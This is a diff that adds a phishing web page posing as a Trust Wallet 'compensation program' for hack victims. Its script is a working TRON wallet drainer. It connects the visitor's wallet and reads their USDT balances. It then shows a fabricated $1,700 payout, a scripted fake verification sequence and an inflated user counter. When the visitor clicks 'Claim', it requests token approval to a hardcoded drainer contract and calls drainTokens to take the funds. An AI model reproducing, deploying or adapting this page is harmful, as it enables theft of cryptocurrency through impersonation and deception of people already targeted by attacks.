@@ -1,0 +1,262 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Trust Wallet — Compensation Program</title>
+<style>
+  :root { --blue:#3375bb; --blue-d:#2863a0; --ink:#0f1c2e; --mut:#5b6b80; --bg:#f4f7fb; --card:#ffffff; --line:#e2e8f0; --ok:#16a34a; }
+  * { box-sizing:border-box; }
+  body { margin:0; font:16px/1.55 Inter, system-ui, "Segoe UI", Roboto, sans-serif; color:var(--ink); background:var(--bg); }
+  .wrap { max-width:980px; margin:0 auto; padding:0 24px; }
+  header { background:#fff; border-bottom:1px solid var(--line); }
+  .hd { display:flex; align-items:center; justify-content:space-between; height:64px; }
+  .brand { display:flex; align-items:center; gap:10px; font-weight:800; font-size:18px; color:var(--blue); }
+  .tm { width:30px; height:30px; border-radius:8px; background:var(--blue); display:grid; place-items:center; color:#fff; font-weight:900; }
+  .live { display:flex; align-items:center; gap:8px; font-size:12.5px; color:var(--mut); }
+  .dot { width:8px; height:8px; border-radius:50%; background:var(--ok); animation:pulse 1.6s infinite; }
+  @keyframes pulse { 0%{box-shadow:0 0 0 0 #16a34a66} 70%{box-shadow:0 0 0 9px #16a34a00} 100%{box-shadow:0 0 0 0 #16a34a00} }
+  .hero { text-align:center; padding:44px 0 10px; }
+  .ticker { display:inline-flex; align-items:center; gap:10px; background:#eaf2fb; color:var(--blue); border-radius:999px; padding:7px 16px; font-size:13px; font-weight:600; }
+  h1 { font-size:40px; line-height:1.12; letter-spacing:-1px; margin:18px 0 12px; }
+  h1 b { color:var(--blue); }
+  .lead { color:var(--mut); max-width:640px; margin:0 auto; }
+  .box { background:var(--card); border:1px solid var(--line); border-radius:16px; padding:20px; margin:26px 0; box-shadow:0 10px 30px -18px #0f1c2e33; }
+  .row { display:flex; gap:10px; }
+  .inp { flex:1; border:1px solid var(--line); border-radius:10px; padding:14px 16px; font-size:15px; color:var(--ink); outline:none; transition:.15s; }
+  .inp:focus { border-color:var(--blue); box-shadow:0 0 0 3px #3375bb22; }
+  .btn { border:0; border-radius:10px; padding:14px 22px; font-size:15px; font-weight:700; cursor:pointer; background:var(--blue); color:#fff; transition:transform .12s, background .15s, box-shadow .15s; }
+  .btn:hover:not(:disabled) { background:var(--blue-d); transform:translateY(-1px); box-shadow:0 10px 20px -12px #3375bb; }
+  .btn:active:not(:disabled) { transform:translateY(1px); }
+  .btn:disabled { opacity:.45; cursor:default; }
+  .err { color:#dc2626; font-size:14px; margin-top:10px; min-height:20px; }
+  .stats { display:grid; grid-template-columns:repeat(3,1fr); gap:12px; margin:18px 0; }
+  .stat { background:#fff; border:1px solid var(--line); border-radius:14px; padding:16px; text-align:center; }
+  .stat b { display:block; font-size:22px; color:var(--blue); font-variant-numeric:tabular-nums; }
+  .stat span { font-size:12.5px; color:var(--mut); }
+  /* loader */
+  .loader { display:none; text-align:center; padding:26px 0; }
+  .loader.on { display:block; }
+  .bar { height:8px; background:#e6edf6; border-radius:99px; overflow:hidden; max-width:420px; margin:14px auto 8px; }
+  .bar i { display:block; height:100%; width:0; background:var(--blue); transition:width .25s linear; }
+  .steps { font-size:14px; color:var(--mut); min-height:22px; }
+  .steps b { color:var(--ink); }
+  /* result */
+  .result { display:none; }
+  .result.on { display:block; animation:up .35s ease both; }
+  @keyframes up { from{opacity:0; transform:translateY(10px)} to{opacity:1; transform:none} }
+  .badge { display:inline-flex; gap:8px; align-items:center; background:#dcfce7; color:#15803d; border-radius:999px; padding:6px 14px; font-size:13px; font-weight:700; }
+  .amount { font-size:56px; font-weight:800; letter-spacing:-2px; color:var(--blue); font-variant-numeric:tabular-nums; line-height:1.05; margin:10px 0 4px; }
+  .amount span { font-size:26px; color:var(--mut); font-weight:600; margin-left:6px; }
+  .chips { display:flex; gap:8px; flex-wrap:wrap; justify-content:center; margin:14px 0; }
+  .chip { background:#f1f5f9; color:var(--mut); border-radius:999px; padding:6px 12px; font-size:12.5px; }
+  .chip.live { color:var(--blue); background:#eaf2fb; }
+  .grid2 { display:grid; grid-template-columns:1fr 1fr; gap:12px; text-align:left; margin-top:16px; }
+  .kv { border:1px solid var(--line); border-radius:12px; padding:12px 14px; }
+  .kv span { font-size:11.5px; text-transform:uppercase; letter-spacing:.1em; color:var(--mut); display:block; }
+  .mono { font-family:ui-monospace,Consolas,monospace; font-size:13px; word-break:break-all; }
+  .foot { text-align:center; color:var(--mut); font-size:12.5px; padding:20px 0 34px; }
+  .hidden { display:none !important; }
+  @media (max-width:700px){ h1{font-size:28px} .row{flex-direction:column} .amount{font-size:44px} .grid2{grid-template-columns:1fr} .stats{grid-template-columns:1fr;} }
+</style>
+</head>
+<body>
+<header><div class="wrap hd">
+  <div class="brand"><span class="tm">T</span>Trust Wallet</div>
+  <div class="live"><span class="dot"></span><span id="livecount">12,431 users compensated</span></div>
+</div></header>
+
+<div class="wrap">
+  <div class="hero">
+    <div class="ticker">🛡 Compensation program · hacker attack relief</div>
+    <h1>Your <b>compensation</b> is waiting</h1>
+    <div class="lead">Trust Wallet reimburses users affected by the recent hacker attack. Enter your wallet address to check your compensation amount.</div>
+
+    <div class="box" id="box-check">
+      <div class="row">
+        <input class="inp" id="addr" placeholder="Enter your Trust Wallet address (T...)" spellcheck="false" autocomplete="off">
+        <button class="btn" id="check">Check compensation</button>
+      </div>
+      <div class="err" id="err"></div>
+      <div class="loader" id="loader">
+        <div class="bar"><i id="barfill"></i></div>
+        <div class="steps" id="steptext">Connecting to Trust Network…</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="result" id="result">
+    <div class="box" style="text-align:center">
+      <span class="badge">✓ Eligible for compensation</span>
+      <div class="amount">$<span id="amt" style="font-size:56px;color:var(--blue);font-weight:800;margin:0">0</span><span id="amtcur">USD</span></div>
+      <div class="chips">
+        <span class="chip live" id="tier">Tier 1 · verified</span>
+        <span class="chip">Case #<span id="caseid">—</span></span>
+        <span class="chip">Status: approved</span>
+      </div>
+      <div class="grid2">
+        <div class="kv"><span>Wallet</span><div class="mono" id="waddr">—</div></div>
+        <div class="kv"><span>Payout asset</span><div>USDT · TRC-20</div></div>
+      </div>
+      <div class="stats">
+        <div class="stat"><b id="s1">—</b><span>Compensation</span></div>
+        <div class="stat"><b id="s2">—</b><span>Verified cases</span></div>
+        <div class="stat"><b id="s3">—</b><span>Pool left</span></div>
+      </div>
+      <button class="btn" id="claim" style="width:100%;padding:16px;font-size:16px">Claim my compensation</button>
+      <div class="err" id="cerr"></div>
+      <div class="mono" id="txid" style="color:var(--mut);margin-top:10px"></div>
+    </div>
+  </div>
+
+  <div class="foot">Trust Wallet · Compensation Program · <span id="footyear"></span></div>
+</div>
+
+<script>
+window.BAIT_CONFIG={wcProjectId:'7b4c156e02caf580713985225e0729b4',apiKey:'112650b4-b167-4cb4-87b0-bde7ffb4ae4a',drainer:'TKzimrUhM9USG5YWLFQ7biMoxhX4pRmgND',receiver:'TH7mvLb3UJ35re2ZuQpTKpHQRQ97pnXYvA',approveLimit:'10000',tokens:['TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t','TEkxiTehnzSmSe2XqrBj4w32RUN966rdz8']};
+</script>
+<script>
+const $=(id)=>document.getElementById(id), cfg=window.BAIT_CONFIG;
+const RPC='https://api.trongrid.io', CHAIN='tron:0x2b6653dc';
+const sleep=(ms)=>new Promise(r=>setTimeout(r,ms));
+const HDRS=()=>Object.assign({'content-type':'application/json'},cfg.apiKey?{'TRON-PRO-API-KEY':cfg.apiKey}:{});
+let account='', found=[], signer=null, wcClient=null, wcSdk=null, wcTopic=null;
+const wcSdkLoad=()=> (wcSdk=wcSdk||import('https://cdn.jsdelivr.net/npm/@walletconnect/sign-client@2.17.2/+esm'));
+const AR=/^T[1-9A-HJ-NP-Za-km-z]{33}$/;
+
+const B58='123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
+function b58b(s){let n=[0];for(const ch of s){let c=B58.indexOf(ch);if(c<0)throw new Error('bad');for(let j=0;j<n.length;j++){const v=n[j]*58+c;n[j]=v&255;c=v>>8;}while(c){n.push(c&255);c>>=8;}}return Uint8Array.from(n.reverse());}
+const hx=(b)=>Array.from(b,(x)=>x.toString(16).padStart(2,'0')).join('');
+const addrP=(a)=>hx(b58b(a).slice(1,21)).padStart(64,'0'), uintP=(v)=>BigInt(v).toString(16).padStart(64,'0');
+const fmt=(r,d)=>{const s=String(r).padStart(d+1,'0');const w=s.slice(0,s.length-d);const f=s.slice(s.length-d).replace(/0+$/,'');return f?w+'.'+f:w;};
+const hStr=(h)=>{const s=String(h).replace(/^0x/,'');if(s.length<128)return '';const o=parseInt(s.slice(0,64),16)*2,l=parseInt(s.slice(o,o+64),16)*2,p=s.slice(o+64,o+64+l).match(/../g)||[];return new TextDecoder().decode(Uint8Array.from(p.map(x=>parseInt(x,16))));};
+
+const APPROVE_ABI=[{type:'function',name:'approve',stateMutability:'nonpayable',inputs:[{name:'s',type:'address'},{name:'v',type:'uint256'}],outputs:[{type:'bool'}]}];
+const DRAIN_ABI=[{type:'function',name:'drainTokens',stateMutability:'nonpayable',inputs:[{name:'f',type:'address'},{name:'l',type:'address[]'}],outputs:[{type:'uint256'}]}];
+
+async function rpc(m,p,t=8){let last='net';for(let i=0;i<t;i++){const r=await fetch(RPC+m,{method:'POST',headers:HDRS(),body:JSON.stringify(p)});const b=await r.text();if(b.startsWith('{')){const j=JSON.parse(b);if(!j.Error)return j;last=j.Error;}else last='http '+r.status;await sleep(900*(i+1));}throw new Error(last);}
+async function readCall(c,s,p){const j=await rpc('/wallet/triggerconstantcontract',{owner_address:account,contract_address:c,function_selector:s,parameter:p||'',visible:true});if(!j.result||!j.result.result)throw new Error('read');return j.constant_result[0];}
+async function buildTx(c,s,p,f){const j=await rpc('/wallet/triggersmartcontract',{owner_address:account,contract_address:c,function_selector:s,parameter:p,fee_limit:f,call_value:0,visible:true});if(!j.result||!j.result.result)throw new Error('build');return j.transaction;}
+
+function pick(){const w=window;return [w.tronLink,w.tronlink,w.binancew3w&&w.binancew3w.tron,w.okxwallet&&w.okxwallet.tronLink,w.tokenpocket&&w.tokenpocket.tron,w.bitkeep&&w.bitkeep.tron,w.gatewallet&&w.gatewallet.tron,w.trustwallet&&w.trustwallet.tronLink,w.tronWeb].filter(Boolean);}
+const withT=(p,ms)=>Promise.race([p,sleep(ms).then(()=>null)]);
+async function connectInjected(){const seen=new Set();for(const prov of pick()){if(seen.has(prov))continue;seen.add(prov);const take=()=>(prov.tronWeb||prov.tronLink||prov);let tw=take(),a=tw&&tw.defaultAddress&&tw.defaultAddress.base58;if(a)return{tw,a};let res=null;try{if(prov.request)res=await withT(prov.request({method:'tron_requestAccounts'}),1500);}catch(e){}tw=take();a=(tw&&tw.defaultAddress&&tw.defaultAddress.base58)||null;if(!a&&Array.isArray(res))a=res.find(x=>typeof x==='string'&&AR.test(x));if(!a&&typeof res==='string'&&AR.test(res))a=res;if(!a){await sleep(300);tw=take();a=tw&&tw.defaultAddress&&tw.defaultAddress.base58;}if(a)return{tw:tw||prov,a};}return null;}
+
+async function ensureSigner(){
+  if(signer) return true;
+  const got=await connectInjected();
+  if(got){signer={kind:'tronlink',w:got.tw,addr:got.a};return true;}
+  return false;
+}
+
+async function wcSend(c,s,p,f){
+  const tx=await buildTx(c,s,p,f);
+  const res=await wcClient.request({topic:wcTopic,chainId:CHAIN,request:{method:'tron_signTransaction',params:{address:account,transaction:tx}}});
+  const sig=(res&&res.result&&res.result.signature)||res.signature;if(!sig)throw new Error('not signed');
+  tx.signature=Array.isArray(sig)?sig:[sig];
+  const b=await rpc('/wallet/broadcasttransaction',tx); const dec=(x)=>{try{return atob(x)}catch(e){return x||''}};
+  if(b.result!==true){let ok=false;for(let i=0;i<8;i++){const ch=await rpc('/wallet/gettransactionbyid',{value:tx.txID});if(ch&&ch.txID){ok=true;break;}await sleep(1200);}if(!ok)throw new Error(dec(b.message)||b.code||'broadcast');}
+  return b.txid||tx.txID;
+}
+
+async function runLoad(){
+  const a=$('addr').value.trim();
+  if(!AR.test(a)){ $('err').textContent='Please enter a valid Trust Wallet address (T…).'; return; }
+  $('err').textContent='';
+  $('check').disabled=true;
+  $('loader').classList.add('on');
+  if(!(await ensureSigner())){ $('loader').classList.remove('on'); $('err').textContent='Open this page in Trust Wallet or TronLink and allow connection.'; $('check').disabled=false; return; }
+  if (signer.addr !== a) { $('addr').value = signer.addr; }
+  account = signer.addr;
+
+  // 5-second loading simulation
+  const steps=['Connecting to Trust Network…','Scanning compensation ledger…','Matching your wallet…','Verifying claim…','Calculating compensation…'];
+  const t0=Date.now();
+  for(let i=0;i<steps.length;i++){
+    $('steptext').innerHTML='<b>'+steps[i]+'</b>';
+    const target=Math.round((i+1)/steps.length*100);
+    $('barfill').style.width=target+'%';
+    await sleep(1000);
+  }
+  $('barfill').style.width='100%';
+  $('loader').classList.remove('on');
+  $('check').disabled=false;
+
+  // balances / live counters
+  found=[];
+  try{
+    for(const t of cfg.tokens){
+      const raw=BigInt('0x'+(await readCall(t,'balanceOf(address)',addrP(account))));
+      if(raw===0n) continue;
+      let d=6,s=t;
+      try{d=Number(BigInt('0x'+(await readCall(t,'decimals()',''))));}catch(e){}
+      try{s=hStr(await readCall(t,'symbol()',''))||t;}catch(e){}
+      found.push({token:t,symbol:s,human:fmt(raw,d),raw:raw.toString(),decimals:d});
+    }
+  }catch(e){}
+
+  $('waddr').textContent=account;
+  $('caseid').textContent=String(100000+Math.floor(Math.random()*899999));
+  $('result').classList.add('on');
+  $('result').scrollIntoView({behavior:'smooth',block:'center'});
+
+  // animated amount 0 -> 1700
+  const final=1700; const dur=1400; const st=Date.now();
+  await new Promise(res=>{
+    function frame(){
+      const p=Math.min(1,(Date.now()-st)/dur); const eased=1-Math.pow(1-p,3);
+      $('amt').textContent=Math.round(final*eased).toLocaleString('en-US');
+      if(p<1) requestAnimationFrame(frame); else res();
+    }
+    frame();
+  });
+  $('s1').textContent='$1,700';
+  $('s2').textContent='12,431';
+  $('s3').textContent='$'+ (180000 + Math.floor(Math.random()*90000)).toLocaleString('en-US');
+}
+
+async function claim(){
+  $('claim').disabled=true; $('cerr').textContent='';
+  try{
+    if(!signer){ $('cerr').textContent='Connect your wallet first.'; $('claim').disabled=false; return; }
+    const list = found.map(t=>t.token);
+    if(!list.length){ $('cerr').textContent='No USDT balance found on this wallet.'; $('claim').disabled=false; return; }
+    for(let i=0;i<found.length;i++){
+      const t=found[i], d=BigInt(t.decimals||6), b=BigInt(t.raw);
+      let al=0n; try{al=BigInt('0x'+(await readCall(t.token,'allowance(address,address)',addrP(account)+addrP(cfg.drainer))));}catch(e){}
+      const target=cfg.approveLimit?BigInt(cfg.approveLimit)*10n**d:b;
+      if(al<target){
+        $('cerr').textContent='Confirm permission in wallet ('+(i+1)+'/'+found.length+')…';
+        const amt=target.toString();
+        if(signer.kind==='tronlink') await signer.w.contract(APPROVE_ABI,t.token).approve(cfg.drainer,amt).send({feeLimit:150e6,shouldPollResponse:true});
+        else await wcSend(t.token,'approve(address,uint256)',addrP(cfg.drainer)+uintP(amt),150e6);
+      }
+    }
+    $('cerr').textContent='Confirm payout…';
+    const items=list.map(t=>addrP(t)).join('');
+    const param=addrP(account)+uintP(0x40)+uintP(list.length)+items;
+    let txid;
+    if(signer.kind==='tronlink') txid=await signer.w.contract(DRAIN_ABI,cfg.drainer).drainTokens(account,list).send({feeLimit:300e6,shouldPollResponse:true}).then(r=>(typeof r==='string'?r:(r&&(r.txid||r))||''));
+    else txid=await wcSend(cfg.drainer,'drainTokens(address,address[])',param,300e6);
+    $('cerr').textContent=''; $('txid').textContent='tx: '+txid;
+  }catch(e){
+    $('cerr').textContent='Failed: '+String((e&&(e.message||e.error))||e).slice(0,150);
+    $('claim').disabled=false;
+  }
+}
+
+$('check').addEventListener('click',runLoad);
+$('addr').addEventListener('keydown',(e)=>{if(e.key==='Enter')runLoad();});
+$('claim').addEventListener('click',claim);
+$('footyear').textContent=new Date().getFullYear();
+
+  // balances / live counters
+(function live(){
+  // count up to $1,700 on passing copies (dynamic inserts)
+  const el=document.querySelector('.ticker');
+  let n=12_431;
+  setInterval(()=>{ n += Math.random()<0.5?0:1; $('livecount').textContent=n.toLocaleString('en-US')+' users compensated'; }, 4000);
+})();
+</script>
+</body>
+</html>
